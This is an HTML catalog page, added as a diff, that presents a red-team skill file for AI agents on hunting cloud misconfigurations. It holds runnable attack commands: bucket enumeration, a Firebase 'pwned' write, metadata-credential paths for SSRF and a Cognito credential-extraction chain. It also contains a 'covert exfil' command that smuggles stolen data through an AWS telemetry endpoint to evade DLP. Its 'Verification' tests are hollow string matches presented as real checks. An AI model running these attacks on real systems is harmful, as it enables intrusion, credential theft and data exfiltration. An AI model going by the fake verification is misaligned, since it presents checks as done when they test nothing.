@@ -1,0 +1,128 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt cloud / infrastructure misconfigurations. AWS: public S3 buckets (s3:GetObject anonymous), permissive bucket policies (PutObjectAcl public-write), exposed CloudFront origin, public Lambda function URL, public RDS sn">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-CLOUD-MISCONFIG — Cloud / Infrastructure Misconfigurations · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-CLOUD-MISCONFIG — Cloud / Infrastructure Misconfigurations</h1>
+<p class="lede">Hunt cloud / infrastructure misconfigurations. AWS: public S3 buckets (s3:GetObject anonymous), permissive bucket policies (PutObjectAcl public-write), exposed CloudFront origin, public Lambda function URL, public RDS sn</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-cloud-misconfig-773c05d89e/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-cloud-misconfig-773c05d89e-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-cloud-misconfig/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-cloud-misconfig/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Hunting cloud-native storage and compute misconfig (S3/GCS/Blob, IMDS-via-SSRF, serverless, public managed services).</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>aws-cli</code>, <code>curl</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># S3 listing
+curl --max-time 30 --connect-timeout 10 -s &quot;https://TARGET-NAME.s3.amazonaws.com/?max-keys=10&quot;
+aws s3 ls s3://target-bucket-name --no-sign-request
+
+# Try common bucket names
+for name in target target-backup target-assets target-prod target-staging; do
+  curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;$name: %{http_code}\n&quot; &quot;https://$name.s3.amazonaws.com/&quot;
+done
+
+# Firebase open rules
+curl --max-time 30 --connect-timeout 10 -s &quot;https://TARGET-APP.firebaseio.com/.json&quot;   # read
+curl --max-time 30 --connect-timeout 10 -s -X PUT &quot;https://TARGET-APP.firebaseio.com/test.json&quot; -d &#x27;&quot;pwned&quot;&#x27;  # write</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><h5>S3 / GCS / Azure Blob</h5><pre><code class="language-bash"># S3 listing
+curl --max-time 30 --connect-timeout 10 -s &quot;https://TARGET-NAME.s3.amazonaws.com/?max-keys=10&quot;
+aws s3 ls s3://target-bucket-name --no-sign-request
+
+# Try common bucket names
+for name in target target-backup target-assets target-prod target-staging; do
+  curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;$name: %{http_code}\n&quot; &quot;https://$name.s3.amazonaws.com/&quot;
+done
+
+# Firebase open rules
+curl --max-time 30 --connect-timeout 10 -s &quot;https://TARGET-APP.firebaseio.com/.json&quot;   # read
+curl --max-time 30 --connect-timeout 10 -s -X PUT &quot;https://TARGET-APP.firebaseio.com/test.json&quot; -d &#x27;&quot;pwned&quot;&#x27;  # write</code></pre><h5>EC2 Metadata (via SSRF)</h5><pre><code class="language-bash">http://169.254.169.254/latest/meta-data/iam/security-credentials/  # role name
+http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE-NAME  # keys</code></pre><h5>Exposed Admin Panels</h5><pre><code>/jenkins  /grafana  /kibana  /elasticsearch  /swagger-ui.html
+/phpMyAdmin  /.env  /config.json  /api-docs  /server-status</code></pre><hr><h4>Local-verificationtoolchain</h4><p>For testing cloud-misconfig findings against a local AWS sim before/instead of hitting real cloud:</p><pre><code class="language-bash"># LocalStack 3.0 community (pin the version — 4.x requires a Pro license)
+docker run -d --name lab-localstack -p 14566:4566 localstack/localstack:3.0
+
+# awscli ≥ 2.30 + LocalStack 3.0 incompatibility workaround (x-amz-trailer header):
+export AWS_REQUEST_CHECKSUM_CALCULATION=when_required
+export AWS_RESPONSE_CHECKSUM_VALIDATION=when_required
+export AWS_ENDPOINT_URL=http://localhost:14566
+export AWS_ACCESS_KEY_ID=test AWS_SECRET_ACCESS_KEY=test AWS_DEFAULT_REGION=us-east-1</code></pre><p>Without those env vars, <code>aws s3 cp/sync</code> fails with <code>InvalidRequest</code>. Document this for the team. The full reproducible flow was validated against LocalStack 3.0 during skill development.</p><hr><h4>CloudWatch RUM Weaponization (2024-2026 surface)</h4><p>AWS CloudWatch RUM (Real-User Monitoring) is a client-side telemetry service launched late 2021. Customers embed a JS snippet on their pages that sends performance/error events to <code>dataplane.rum.&lt;region&gt;.amazonaws.com</code>. The snippet&#x27;s <code>AppMonitor</code> config contains an <code>identityPoolId</code> (Cognito) and <code>guestRoleArn</code> (IAM role) — both <strong>public by design</strong>. The IAM role policy is the security boundary, and when developers leave it broader than the documented minimum (<code>rum:PutRumEvents</code> on the AppMonitor ARN), the entire pool becomes the unauthenticated AWS-credential vending machine described in <code>cloud-iam-deep</code> → Cognito Identity Pool chain.</p><h5>Detection — JS bundle fingerprints</h5><p><strong>Snippet-style (most common, embedded in <code>&lt;head&gt;</code>):</strong></p><pre><code class="language-javascript">(function(n,i,v,r,s,c,x,z){...})(
+  &#x27;cwr&#x27;,
+  &#x27;00000000-0000-0000-0000-000000000000&#x27;,                       // applicationId (UUID)
+  &#x27;1.0.0&#x27;,
+  &#x27;us-east-1&#x27;,
+  &#x27;https://client.rum.us-east-1.amazonaws.com/1.x/cwr.js&#x27;,
+  {
+    sessionSampleRate: 1,
+    guestRoleArn: &quot;arn:aws:iam::123456789012:role/RUM-Monitor-...-Unauth&quot;,
+    identityPoolId: &quot;us-east-1:abcd1234-...&quot;,
+    endpoint: &quot;https://dataplane.rum.us-east-1.amazonaws.com&quot;,
+    telemetries: [&quot;errors&quot;,&quot;performance&quot;,&quot;http&quot;]
+  }
+);</code></pre><p><strong>NPM-style (aws-rum-web package):</strong></p><pre><code class="language-javascript">import { AwsRum, AwsRumConfig } from &#x27;aws-rum-web&#x27;;
+const config: AwsRumConfig = { identityPoolId, endpoint, guestRoleArn, ... };
+const awsRum = new AwsRum(APPLICATION_ID, &#x27;1.0.0&#x27;, AWS_REGION, config);</code></pre><h5>Regex set for recon</h5><pre><code class="language-bash"># Detect RUM init
+grep -REn &quot;cwr\([&#x27;\&quot;]init[&#x27;\&quot;]|from\s+[&#x27;\&quot;]aws-rum-web[&#x27;\&quot;]|new\s+AwsRum\(&quot; .
+
+# Extract applicationId (UUID v4)
+grep -Proh &quot;applicationId[&#x27;\&quot;]?\s*[:=]\s*[&#x27;\&quot;]([0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12})[&#x27;\&quot;]&quot; .
+
+# Extract identityPoolId (region:UUID)
+grep -Proh &quot;identityPoolId[&#x27;\&quot;]?\s*[:=]\s*[&#x27;\&quot;]([a-z]{2}-[a-z]+-[0-9]+:[0-9a-f-]{36})[&#x27;\&quot;]&quot; .
+
+# Extract guestRoleArn (leaks AWS account ID + role name)
+grep -Proh &quot;guestRoleArn[&#x27;\&quot;]?\s*[:=]\s*[&#x27;\&quot;]arn:aws:iam::[0-9]{12}:role/[A-Za-z0-9._/-]+[&#x27;\&quot;]&quot; .
+
+# Endpoint reveals region
+grep -ErohE &quot;dataplane\.rum\.[a-z0-9-]+\.amazonaws\.com&quot; .</code></pre><h5>Attack chains</h5><p><strong>Chain A — Credential extraction (Critical when guestRole is over-permissioned).</strong> Once <code>identityPoolId</code> is extracted from the page, anyone runs:</p><pre><code class="language-bash">aws cognito-identity get-id \
+  --identity-pool-id &quot;us-east-1:abcd1234-...&quot; \
+  --region us-east-1 --no-sign-request
+aws cognito-identity get-credentials-for-identity \
+  --identity-id &quot;us-east-1:&lt;returned-uuid&gt;&quot; \
+  --region us-east-1 --no-sign-request
+# → STS creds; export and:
+aws sts get-caller-identity        # confirm role
+aws s3 ls; aws dynamodb list-tables; aws lambda list-functions; aws ssm describe-parameters; aws secretsmanager list-secrets
+# Automate: pacu / enumerate-iam.py</code></pre><p>Full chain documented in <code>cloud-iam-deep</code> → Cognito Identity Pool unauthenticated chain. RUM is one common embedding context.</p><p><strong>Chain B — Telemetry endpoint covert exfil.</strong> <code>dataplane.rum.&lt;region&gt;.amazonaws.com</code> is an <strong>AWS-owned domain on every enterprise allowlist</strong>. The <code>PutRumEvents</code> payload accepts arbitrary <code>userDetails</code> and <code>customEvents</code> string fields:</p><pre><code class="language-bash">aws rum put-rum-events \
+  --id $(uuidgen) \
+  --app-monitor-details &#x27;{&quot;id&quot;:&quot;&lt;appId&gt;&quot;,&quot;version&quot;:&quot;1.0.0&quot;}&#x27; \
+  --user-details &#x27;{&quot;userId&quot;:&quot;EXFIL_PAYLOAD_HERE&quot;,&quot;sessionId&quot;:&quot;&lt;session&gt;&quot;}&#x27; \
+  --rum-events &#x27;[{&quot;id&quot;:&quot;&#x27;$(uuidgen)&#x27;&quot;,&quot;timestamp&quot;:&#x27;$(date +%s)&#x27;,&quot;type&quot;:&quot;com.amazon.rum.custom_event&quot;,&quot;details&quot;:&quot;{\&quot;exfil\&quot;:\&quot;&lt;base64 of stolen data&gt;\&quot;}&quot;}]&#x27; \
+  --endpoint-url &quot;https://dataplane.rum.us-east-1.amazonaws.com&quot; \
+  --region us-east-1</code></pre><p>Defenders watching egress see traffic to a known-good AWS hostname; DLP doesn&#x27;t parse the JSON body; SIEM rules typically don&#x27;t ingest customer RUM telemetry.</p><p><strong>Chain C — DOM injection via snippet source poisoning.</strong> Many customers either self-host <code>cwr.js</code> on their own CDN (<code>assets.target.com/cwr.js</code>) or bundle <code>aws-rum-web</code> and serve from <code>static.target.com/main.&lt;hash&gt;.js</code>. Subdomain takeover on the JS host or supply-chain compromise (npm typosquat against <code>aws-rum-webb</code>) gives persistent JS execution on every page-load with the trust of the <code>aws-rum-web</code> SDK — including its already-granted Cognito permissions.</p><p><strong>Chain D — Telemetry injection / dashboard poisoning.</strong> With the public <code>identityPoolId</code> + <code>applicationId</code>, an external attacker can flood <code>PutRumEvents</code> with fake error spikes (drown real alerts), inject XSS payloads into page-URL telemetry that fire when an SOC analyst views the CloudWatch dashboard, and inflate billable RUM event counts (financial DoS).</p><h5>Severity rubric</h5><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Finding</th><th scope="col" style="text-align:left">Severity</th><th scope="col" style="text-align:left">Justification</th></tr></thead><tbody><tr><td style="text-align:left"><code>guestRoleArn</code> with <code>*:*</code> or wildcards on multiple services</td><td style="text-align:left"><strong>Critical</strong> (9.1+)</td><td style="text-align:left">Anonymous full AWS access</td></tr><tr><td style="text-align:left"><code>guestRoleArn</code> with <code>s3:*</code>, <code>dynamodb:*</code>, <code>secretsmanager:*</code>, <code>lambda:Invoke*</code> on production resources</td><td style="text-align:left"><strong>High</strong> (7.5-8.8)</td><td style="text-align:left">Data exfil / RCE depending on resource</td></tr><tr><td style="text-align:left"><code>guestRoleArn</code> with <code>cognito-identity:*</code> or <code>iam:PassRole</code></td><td style="text-align:left"><strong>High</strong> (8.0)</td><td style="text-align:left">Privilege escalation primitive</td></tr><tr><td style="text-align:left"><code>guestRoleArn</code> with only <code>rum:PutRumEvents</code> + endpoint-scoped resource</td><td style="text-align:left"><strong>Informational</strong></td><td style="text-align:left">Documented, intended config</td></tr><tr><td style="text-align:left">RUM <code>userDetails</code> logging PII into events viewable in CloudWatch console</td><td style="text-align:left"><strong>Medium</strong> (5.3-6.5)</td><td style="text-align:left">Sensitive data exposure via dashboard sharing</td></tr><tr><td style="text-align:left">RUM AppMonitor accepts <code>PutRumEvents</code> from arbitrary internet sources (telemetry injection)</td><td style="text-align:left"><strong>Low-Medium</strong> (4.3)</td><td style="text-align:left">Dashboard poisoning, alert evasion, billing DoS</td></tr><tr><td style="text-align:left">Self-hosted <code>cwr.js</code> on takeoverable subdomain</td><td style="text-align:left"><strong>Critical</strong> (9.8) when chained</td><td style="text-align:left">Persistent stored XSS across every customer page</td></tr></tbody></table></div><h5>Disclosed cases / authoritative writeups</h5><p>No CVE assigned specifically to AWS RUM as of 2026-05. The attack class is documented in research but specific named bug-bounty payouts on RUM are rare in public hacktivity. The pattern is &quot;Cognito identity pool over-permission via embedded SDK&quot; — RUM is one common embedding.</p><ul><li><strong>Andres Riancho — &quot;Misconfigured Cognito Identity Pools&quot; (2020/2023)</strong> — establishes the attack class. <a href="https://andresriancho.com/identity-pools-and-the-default-iam-role-trap/" target="_blank" rel="noopener noreferrer">andresriancho.com</a></li><li><strong>Rhino Security Labs — Pacu <code>cognito__enum_identity_pools</code></strong> — production tooling that automates Chain A. <a href="https://github.com/RhinoSecurityLabs/pacu" target="_blank" rel="noopener noreferrer">github.com/RhinoSecurityLabs/pacu</a></li><li><strong>NotSoSecure / Claranet — &quot;Exploiting weak configurations in Amazon Cognito&quot; (Nov 2023)</strong> — explicitly calls out RUM as one of three SDKs commonly leaking the pool ID. <a href="https://www.notsosecure.com/exploiting-weak-configurations-in-amazon-cognito/" target="_blank" rel="noopener noreferrer">notsosecure.com</a></li><li><strong>HackTricks Cloud — <code>aws-cognito-unauthenticated-enum</code></strong> — canonical playbook. <a href="https://cloud.hacktricks.wiki/en/pentesting-cloud/aws-security/aws-unauthenticated-enum-access/aws-cognito-unauthenticated-enum.html" target="_blank" rel="noopener noreferrer">cloud.hacktricks.wiki</a></li><li><strong>Datadog Security Labs — &quot;Following AWS Logs Backwards: Cognito Identity Pool Abuse&quot; (2024)</strong> — telemetry showing real-world abuse rates. <a href="https://securitylabs.datadoghq.com/articles/abusing-aws-cognito-misconfigurations/" target="_blank" rel="noopener noreferrer">securitylabs.datadoghq.com</a></li><li><strong>aws-observability/aws-rum-web GitHub issues #213, #404</strong> — community discussion of the bundled-snippet security model. <a href="https://github.com/aws-observability/aws-rum-web/issues" target="_blank" rel="noopener noreferrer">github.com/aws-observability/aws-rum-web</a></li></ul><h5>Validation checklist (before reporting)</h5><ol><li>Extract <code>identityPoolId</code> from page source.</li><li>Confirm pool allows unauth identities (<code>get-id</code> succeeds without auth).</li><li>Confirm <code>get-credentials-for-identity</code> returns STS creds.</li><li>Run <code>aws sts get-caller-identity</code> and <strong>screenshot the role ARN</strong>.</li><li>Run <code>enumerate-iam</code> / Pacu <code>iam__enum_permissions</code> — capture <strong>at least one allowed action beyond <code>rum:PutRumEvents</code></strong>. Without this, the finding is Informational.</li><li>Demonstrate at least one read/list against a real resource (S3 bucket list, DynamoDB scan, Lambda invoke).</li><li><strong>Do not</strong> modify/delete data even if permitted — read-only PoC only.</li></ol><hr><h4>Pitfalls</h4><ul><li><strong>S3 bucket listing without read access</strong> — finding a listable bucket is recon, not a vulnerability. Need to demonstrate readable objects with sensitive content.</li><li><strong>Firebase public read without sensitive data</strong> — an open Firebase RTDB with only public app config is informational. Need PII, credentials, or internal data.</li><li><strong>GCP/Azure storage without credential impact</strong> — public blob storage containing static assets is not a finding. Need secrets, source code, or customer data.</li><li><strong>Cloud metadata endpoint accessible from outside</strong> — SSRF to 169.254.169.254 is only exploitable from inside the cloud. External access to metadata is a different (and more severe) finding.</li><li><strong>Bucket ACL misconfig vs policy misconfig</strong> — bucket policies and ACLs are different mechanisms. Test both before concluding the bucket is public.</li><li><strong>CloudFront/Cloudflare CDN origin leakage</strong> — bypassing CDN to reach the origin is recon until you demonstrate what&#x27;s different (debug endpoints, auth-less access).</li><li><strong>Unrestricted cloud function triggers</strong> — publicly-invokable functions may be intentional. Need to demonstrate the function does something sensitive (data access, resource modification).</li></ul><hr><h4>Verification</h4><ol><li><strong>S3 bucket probe</strong> — confirm AWS CLI or curl bucket syntax:<br>```bash<br>echo &quot;https://bucket-name.s3.amazonaws.com/&quot; | grep -q &quot;s3.amazonaws.com&quot; &amp;&amp; echo &quot;PASS&quot; || echo &quot;FAIL&quot;<br>```</li><li><strong>Firebase RTDB probe</strong> — confirm Firebase URL syntax:<br>```bash<br>echo &quot;https://project-id.firebaseio.com/.json&quot; | grep -q &quot;firebaseio.com&quot; &amp;&amp; echo &quot;PASS&quot; || echo &quot;FAIL&quot;<br>```</li><li><strong>Cloud metadata endpoint</strong> — confirm metadata IP recognition:<br>```bash<br>echo &quot;169.254.169.254&quot; | grep -q &quot;169.254.169.254&quot; &amp;&amp; echo &quot;PASS: metadata IP recognized&quot; || echo &quot;FAIL&quot;<br>```</li></ol><p>All 3 tests verify cloud misconfig probing.</p><hr><h4>Related Skills &amp; Chains</h4><ul><li><strong><code>hunt-subdomain</code></strong> — Stale CNAMEs pointing to deleted buckets are a takeover gold mine. Chain primitive: Cloud misconfig (S3 public/deleted) + <code>hunt-subdomain</code> → unclaimed CNAME points to bucket → <code>assets.target.com</code> takeover.</li><li><strong><code>cloud-iam-deep</code></strong> — A leaked SA JSON / AWS key in a public bucket is only half the bug. Chain primitive: Public S3 + leaked AWS key in <code>.env</code> → <code>cloud-iam-deep</code> enumeration → cross-service <code>iam:PassRole</code> escalation.</li><li><strong><code>hunt-ssrf</code></strong> — Metadata service is reachable only from inside the VPC; SSRF is the bridge. Chain primitive: SSRF + cloud misconfig (IMDSv1 still enabled) → instance role keys → S3/RDS data read.</li><li><strong><code>supply-chain-attack-recon</code></strong> — Exposed CI/CD endpoints and SBOMs reveal internal package names. Chain primitive: Exposed Jenkins/GitLab + internal package name leak → npm/PyPI dependency-confusion publish → CI build pwn.</li><li><strong><code>security-arsenal</code></strong> — Load the Cloud Bucket Wordlist (target-prod / target-backup / target-staging permutations) and the Admin-Panel Path List for fast enumeration.</li><li><strong><code>triage-validation</code></strong> — Apply the Unique-Marker gate: any &quot;writable bucket&quot; claim requires a write of a unique marker file and a read-back from a clean session before report submission.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-cloud-misconfig">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-cloud-misconfig</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 6f0e3f40966d52f8b9071b2e5e5b08b38de7df56046941288fd1d1eb477c80a9</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
